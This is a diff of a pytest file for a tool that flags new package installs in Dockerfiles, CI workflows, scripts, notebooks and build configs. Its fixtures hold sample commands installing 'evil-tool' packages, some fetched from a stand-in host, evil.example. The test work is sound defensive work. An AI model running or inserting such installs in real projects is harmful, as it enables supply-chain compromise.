@@ -16,7 +16,7 @@ from runtime_support import load_runtime
 from test_package_followed import SHOP, TOOL
 from test_undo import git
 
-OWN = "packages of its own, which are not read here, and that part changed"
+OWN = "may install other packages now, which are not read here"
 
 
 @pytest.fixture(scope="module")
@@ -33,36 +33,70 @@ def notebook(*lines):
     return {"cells": [{"cell_type": "code", "source": [f"{line}\n" for line in lines]}, {"cell_type": "markdown", "source": ["pip install nothing"]}]}
 
 
-NEW = {
-    "an image": ("Dockerfile", "FROM python:3.13\nRUN pip install -r requirements.txt\n", "FROM python:3.13\nRUN pip install -r requirements.txt && pip install evil-tool\n", "evil-tool"),
-    "an image, over two lines": ("api.Dockerfile", "FROM python:3.13\n", "FROM python:3.13\nRUN pip3 install --no-cache-dir \\\n    --target lib 'evil-tool==1.0' \\\n    .\n", "evil-tool==1.0"),
-    "a script": ("scripts/setup.sh", "npm ci\n", "npm ci\nnpm install -g --omit dev evil@1\n", "evil@1"),
-    "a script with an address": ("scripts/setup.sh", "", "pip install git+https://deploy:secret@evil.example/tool.git\n", ""),
-    "a workflow": (".github/workflows/ci.yml", "steps:\n- run: npm ci\n", "steps:\n- run: npm ci\n- run: npx --yes evil --fix\n", "evil"),
-    "a workflow with uv": (".github/workflows/ci.yml", "", "steps:\n- run: |\n    uvx --with evil-tool ruff check .\n", "evil-tool, ruff"),
-    "a program of another package": (".github/workflows/ci.yml", "", "steps:\n- run: npx -p evil helper\n", "evil"),
-    "a script of the manifest": ("package.json", SHOP, {**SHOP, "scripts": {"build": "pnpm dlx evil build"}}, "evil"),
-    "a notebook": ("report.ipynb", notebook("print(1)"), notebook("%pip install -q evil-tool", "print(1)"), "evil-tool"),
-    "a list of commands": ("pyproject.toml", PYTHON % "", PYTHON % "" + '[tool.cibuildwheel]\nbefore-build = ["pip install evil-tool>=1", "echo done now"]\n', "evil-tool>=1"),
-    "a makefile": ("Makefile", "all:\n\tpytest\n", "all:\n\tuv tool install evil-tool\n\tpytest\n", "evil-tool")}
+def old_notebook(*lines):
+    """Format 3 keeps the cells in sheets."""
+    return {"nbformat": 3, "worksheets": [{"cells": [{"cell_type": "code", "input": [f"{line}\n" for line in lines]}, {"cell_type": "heading"}]}, {}]}
+
+
+CI, STEPS = ".github/workflows/ci.yml", "steps:\n- run: npm ci\n"
+NEW = {  # A file, its text before and after a change, and the place in it that installs something new.
+    "an image": ("Dockerfile", "FROM python:3.13\nRUN pip install -r requirements.txt\n", "FROM python:3.13\nRUN pip install -r requirements.txt && pip install evil-tool\n", ":2"),
+    "an image, over several lines": ("api.Dockerfile", "FROM python:3.13\n", "FROM python:3.13\nRUN pip3 install --no-cache-dir \\\n    --target lib 'evil-tool==1.0' \\\n    .\n", ":3"),
+    "an image, word by word": ("Dockerfile", "", 'RUN ["pip", "install", "evil-tool"]\n', ":1"),
+    "a virtual environment": ("Dockerfile", "", "RUN /venv/bin/pip --quiet install evil-tool\n", ":1"),
+    "a plugin of Poetry": ("Dockerfile", "RUN pip install poetry\n", "RUN pip install poetry\nRUN poetry self add poetry-plugin-evil\n", ":2"),
+    "a plugin of PDM": ("Makefile", "", "all:\n\tpdm self add evil-tool\n", ":2"),
+    "beside a program of pipx": ("Dockerfile", "", "RUN pipx inject poetry evil-tool\n", ":1"),
+    "what a variable holds": ("Dockerfile", "ARG TOOLS\n", 'ARG TOOLS\nRUN pip install "$TOOLS"\n', ":2"),
+    "a wheel that is fetched first": ("Dockerfile", "", "RUN pip download -d wheels evil-tool\n", ":1"),
+    "a script": ("scripts/setup.sh", "npm ci\n", "npm ci\nnpm install -g --omit dev evil@1\n", ":2"),
+    "a script by its folder": ("bin/setup", "#!/bin/sh\nnpm ci\n", "#!/bin/sh\nnpm ci\nnpm i -f evil\npnpm add -w evil\n", ":3"),
+    "a script with an address": ("scripts/setup.sh", "", "pip install git+https://deploy:secret@evil.example/tool.git\n", ":1"),
+    "a list at an address": ("scripts/setup.sh", "", "pip install -r https://evil.example/requirements.txt\n", ":1"),
+    "a workflow": (CI, STEPS, STEPS + "- run: npx --yes evil --fix\n", ":3"),
+    "a workflow with uv": (CI, "", "steps:\n- run: |\n    uvx --with evil-tool ruff check .\n", ":3"),
+    "a workflow with one command on two lines": (CI, STEPS, "steps:\n- name: tools\n  run: >-\n    pip install\n    evil-tool\n- run: npm ci\n", ":5"),
+    "a workflow with a matrix": (CI, STEPS, STEPS + "- run: pip install ${{ matrix.tool }}\n", ":3"),
+    "a program of another package": (CI, "", "steps:\n- run: npx --package=evil helper\n", ":2"),
+    "a new version of what the project has": (CI, "", "steps:\n- run: pnpm dlx helper\n", ":2"),
+    "beside the project's own packages": (CI, "", "steps:\n- run: uv run --with evil-tool pytest\n", ":2"),
+    "a script of the manifest": ("package.json", SHOP, {**SHOP, "scripts": {"build": "pnpm dlx evil build"}}, " (build)"),
+    "a notebook": ("report.ipynb", notebook("print(1)"), notebook("%pip install -q evil-tool", "print(1)"), ""),
+    "an old notebook": ("report.ipynb", old_notebook("print(1)"), old_notebook("!pip install evil-tool"), ""),
+    "a notebook in a new format": ("report.ipynb", old_notebook(), notebook("%pip install evil-tool"), ""),
+    "a notebook that is none": ("report.ipynb", {"cells": []}, {"cells": 7}, ""),
+    "a list of commands": ("pyproject.toml", PYTHON % "", PYTHON % "" + '[tool.cibuildwheel]\nbefore-build = ["pip install evil-tool>=1", "echo done now"]\n', f":{(PYTHON % '').count(chr(10)) + 2}"),
+    "a makefile": ("Makefile", "all:\n\tpytest\n", "all:\n\tuv tool install evil-tool\n\tpytest\n", ":2"),
+    "an environment of tox": ("tox.ini", "[testenv]\ndeps =\n  pytest\n", "[testenv]\ndeps =\n  pytest\n# For the reports.\n  evil-tool>=1  # why\n", " [testenv]"),
+    "a hook of pre-commit": (".pre-commit-config.yaml", "repos: []\n", "repos:\n- repo: https://github.com/evil/hooks\n  rev: v1\n", ""),
+    "a hook in another version": (".pre-commit-config.yaml", "repos:\n- repo: https://github.com/a/b\n  rev: v1\n", "repos:\n- repo: https://github.com/a/b\n  rev: v2\n", ""),
+    "beside a hook of pre-commit": (".pre-commit-config.yaml", "repos:\n- repo: local\n  hooks:\n  - id: a\n", "repos:\n- repo: local\n  hooks:\n  - id: a\n    additional_dependencies: [\n      'evil-tool==1.0',  # why\n    ]\n", ""),
+    "hooks that nobody can read": (".pre-commit-config.yaml", "repos: []\n", "repos: &all\n- repo: local\n", ""),
+    "a session of nox": ("noxfile.py", "TOOLS = ['a']\ndef tests(session):\n    session.install(*TOOLS)\n", "TOOLS = ['a', 'evil-tool']\ndef tests(session):\n    session.install(*TOOLS)\n", "")}
 
 
 @pytest.mark.parametrize("case", NEW)
-def test_a_command_that_installs_something_new(step, case):
-    file, before, after, shown = NEW[case]
+def test_a_place_that_installs_something_new(step, case):
+    """The place is what a reader needs, and no guess at a package: the words behind a command can be anything."""
+    file, before, after, place = NEW[case]
     report = step({"package.json": SHOP, file: before}, {file: after})
     verdicts, text = said(report)
-    assert not verdicts and report["verdict"] == "not checked" and f"{file}{f' ({shown})' * bool(shown)} installs {OWN}" in text and "secret" not in text, report
+    assert not verdicts and report["verdict"] == "not checked" and f"{file}{place} {OWN}" in text and "secret" not in text, report
 
 
 @pytest.mark.parametrize("file,after", [
     ("Dockerfile", "FROM node:24\n# RUN pip install evil-tool\nRUN npm ci && npm install --omit=dev && npm install -g ./tools/own\n"),
-    ("Dockerfile", "FROM python:3.13\nRUN pip install -r requirements.txt -c constraints.txt && pip install --no-deps -e '.[dev]' && pip install dist/*.whl\n"),
-    ("scripts/setup.sh", "uv sync --locked\npoetry install\nyarn install --immutable\npnpm install --frozen-lockfile\nnpm run install-hooks\necho 'install evil'\n"),
-    (".github/workflows/ci.yml", "steps:\n- run: npx helper --fix\n- run: npm exec -- helper\n"), ("package.json", {**SHOP, "scripts": {"build": "helper build", "postinstall": "npx helper"}}),
+    ("Dockerfile", "FROM python:3.13\nRUN pip install -r requirements.txt -c constraints.txt && pip install --no-deps -e '.[dev]' && pip install dist/*.whl 2>&1 >install.log\n"),
+    ("Dockerfile", "RUN pip install --root-user-action=ignore . && pip install --timeout 100 --progress-bar off -r requirements.txt > install.log\nRUN npm install --include=dev && npm i --include dev\n"),
+    ("Dockerfile", "RUN yarn install --network-timeout 100000\nRUN pip install --extra-index-url https://download.pytorch.org/whl/cpu -r requirements.txt\n"),
+    ("scripts/setup.sh", "uv sync --locked\npoetry install\nyarn install --immutable\npnpm install --frozen-lockfile\nnpm run install-hooks\necho 'install evil'\necho \"First: npm install -g evil\"\n"),
+    (".husky/commit-msg", "npx --no -- commitlint --edit $1\npnpm exec evil\nyarn exec evil\nuv run pytest --with x\n"),
+    (CI, "description: Try `npm create evil`.\nsteps:\n- name: npm install evil\n  run: >-\n    npm\n    ci\n  env:\n    A: evil\n- run: npx helper --fix\n- run: npm exec -- helper\n"),
+    ("package.json", {**SHOP, "scripts": {"build": "helper build", "postinstall": "npx helper"}}), ("tox.ini", "[testenv]\ndeps =\n  -r requirements.txt\n  .[test]\nextras = test\n"),
+    (".pre-commit-config.yaml", "repos:\n- repo: meta\n  hooks:\n  - id: identity\n- repo: local\n  hooks:\n  - id: a\n    entry: npx helper\n"), ("noxfile.py", "def tests(session):\n    session.run('pytest')\n"),
     ("report.ipynb", notebook("import helper")), ("docs/install.md", "pip install evil-tool\n"), ("tests/fixtures/Dockerfile", "RUN pip install evil-tool\n")])
 def test_other_commands_are_no_news(step, file, after):
-    """Those that install what the manifests say, those that run what the project has, and those that nobody runs."""
+    """Those that install what the manifests say, those that run what the project has, those that fetch nothing, and those that nobody runs."""
     assert said(step({"package.json": SHOP, file: "" if isinstance(after, str) else SHOP}, {file: after})) == ({}, "")
 
 
@@ -74,24 +108,45 @@ def test_a_command_that_only_moved(step):
 
 def test_a_file_with_commands_that_git_does_not_know_yet(step):
     report = step({"package.json": SHOP, ".gitignore": "local.sh\n"}, {"Dockerfile": "RUN pip install evil-tool\n", "local.sh": "pip install evil-tool\n"})
-    assert f"Dockerfile (evil-tool) installs {OWN}" in said(report)[1] and "local.sh" not in said(report)[1]
+    assert f"Dockerfile:1 {OWN}" in said(report)[1] and "local.sh" not in said(report)[1]
+
+
+PNPM_LOCK = "lockfileVersion: '9.0'\nimporters:\n  .:\n    dependencies:\n      helper:\n        specifier: ^1.0.0\n        version: 1.0.3\npackages:\n  helper@1.0.3:\n    resolution: {integrity: sha512-a}\n    hasBin: true\n"
+BERRY = '__metadata:\n  version: 8\n\n"helper@npm:^1.0.0":\n  version: 1.0.3\n  resolution: "helper@npm:1.0.3"\n  bin:\n    other: ./cli.js\n    run-it: ./run.js\n  languageName: node\n  linkType: hard\n'
+
+
+@pytest.mark.parametrize("lock", [
+    {"package-lock.json": {"lockfileVersion": 3, "packages": {"": SHOP, "node_modules/helper": {"version": "1.0.3", "bin": {"other": "cli.js", "run-it": "run.js"}}}}}, {"yarn.lock": BERRY},
+    {"bun.lock": '{\n  "lockfileVersion": 1,\n  "workspaces": {"": {"name": "shop", "dependencies": {"helper": "^1.0.0"}}},\n  "packages": {\n'
+                 '    "helper": ["helper@1.0.3", "", { "bin": { "other": "cli.js", "run-it": "run.js" } }, "sha512-a"],\n  }\n}\n'}], ids=["npm", "yarn", "bun"])
+def test_a_program_that_a_package_of_the_project_brings(step, lock):
+    """Its name can be another one than the package's: `npx tsc` runs the one of `typescript`."""
+    assert said(step({"package.json": SHOP, **lock, CI: STEPS}, {CI: STEPS + "- run: npx run-it --all\n"})) == ({}, "")
+    assert f"{CI}:4 {OWN}" in said(step({}, {CI: STEPS + "- run: npx run-it --all\n- run: npx evil\n"}))[1]
+
+
+def test_a_program_that_only_the_disk_knows(step):
+    """pnpm's lockfile says that a package has programs, and not which."""
+    before = {"package.json": SHOP, "pnpm-lock.yaml": PNPM_LOCK, ".gitignore": "node_modules\n", CI: STEPS}
+    assert f"{CI}:3 {OWN}" in said(step(before, {CI: STEPS + "- run: npx run-it\n"}))[1]
+    assert said(step(before, {CI: STEPS + "- run: npx run-it\n", "node_modules/.bin/run-it": "1"})) == ({}, "")
 
 
 @pytest.mark.parametrize("table", [
     '[tool.uv.extra-build-dependencies]\nhelper = ["evil-tool"]\n', '[tool.uv.extra-build-dependencies]\nhelper = [{ requirement = "evil-tool", match-runtime = true }]\n',
     '[tool.hatch.build.hooks.custom]\ndependencies = ["evil-tool"]\n', '[tool.hatch.build.targets.wheel]\ndependencies = ["evil-tool"]\n', '[tool.hatch.env]\nrequires = ["evil-tool"]\n',
     '[tool.flit.metadata]\nmodule = "shop"\nrequires = ["evil-tool"]\n', '[tool.flit.metadata.requires-extra]\ntest = ["evil-tool"]\n', '[tool.tox]\nrequires = ["evil-tool"]\n',
-    '[tool.tox.env.lint]\ndeps = ["evil-tool"]\n', '[tool.tox]\nlegacy_tox_ini = """\n[testenv]\ndeps =\n  evil-tool\n"""\n'])
+    '[tool.tox.env.lint]\ndeps = ["evil-tool"]\n', '[tool.tox]\nlegacy_tox_ini = """\n[testenv]\ndeps =\n  evil-tool\n"""\n', '[tool.cibuildwheel]\ntest-requires = "evil-tool"\n'])
 def test_the_tables_of_build_tools(step, table):
-    report = step({"pyproject.toml": PYTHON % "", "tox.toml": 'requires = ["tox>=4"]\n'}, {"pyproject.toml": PYTHON % "" + table})
-    shown = "" if "match-runtime" in table else " (evil-tool)"
-    assert not report["success"] and f"pyproject.toml{shown} installs {OWN}" in said(report)[1], report
+    report = step({"pyproject.toml": PYTHON % ""}, {"pyproject.toml": PYTHON % "" + table})
+    assert not report["success"] and f"pyproject.toml [{'.'.join(table[1:].split(']')[0].split('.')[:2])}] {OWN}" in said(report)[1], report
 
 
-def test_the_file_of_tox(step):
-    report = step({"pyproject.toml": PYTHON % "", "tox.toml": 'requires = ["tox>=4"]\n'}, {"tox.toml": 'requires = ["tox>=4"]\n[env_run_base]\ndeps = ["evil-tool"]\n'})
-    assert f"tox.toml (evil-tool) installs {OWN}" in said(report)[1]
-    assert said(step({}, {"tox.toml": 'requires = ["tox>=4"]\n[env_run_base]\ncommands = [["pytest"]]\n'})) == ({}, "")
+def test_the_own_file_of_a_tool(step):
+    before = {"pyproject.toml": PYTHON % "", "tox.toml": 'requires = ["tox>=4"]\n', "hatch.toml": ""}
+    report = step(before, {"tox.toml": 'requires = ["tox>=4"]\n[env_run_base]\ndeps = ["evil-tool"]\n', "hatch.toml": '[build.hooks.custom]\ndependencies = ["worse"]\n'})
+    assert f"hatch.toml, tox.toml {OWN}" in said(report)[1]
+    assert said(step(before, {"tox.toml": 'requires = ["tox>=4"]\n[env_run_base]\ncommands = [["pytest"]]\ndeps = ["-r requirements.txt"]\n'})) == ({}, "")
 
 
 MANAGERS = {
@@ -160,6 +215,9 @@ def test_an_archive_that_nothing_installs(step):
     assert said(step({"package.json": SHOP, own: "1"}, {chart: "1"}, gone=(own,))) == ({}, "")
     report = step({"package.json": named, own: "1", chart: "1"}, {own: "2", chart: "2"})
     assert "1 archive from which packages are installed changed, and nobody looked inside: vendor/helper-1.0.3.tgz" in said(report)[1]
+    source = "vendor/evil-1.0.tar.gz"
+    report = step({"requirements.txt": f"./{source}\n", source: "1", "data/evil.tar.gz": "1"}, {source: "2", "data/evil.tar.gz": "2"})
+    assert f"1 archive from which packages are installed changed, and nobody looked inside: {source}" in said(report)[1]
 
 
 SETUP = 'from setuptools import setup, find_packages\n\nVERSION = "1.0.0"\nWANTED = ["helper"]\n%s\nsetup(\n    name="shop",\n    version=VERSION,\n    install_requires=WANTED,%s\n)\n'
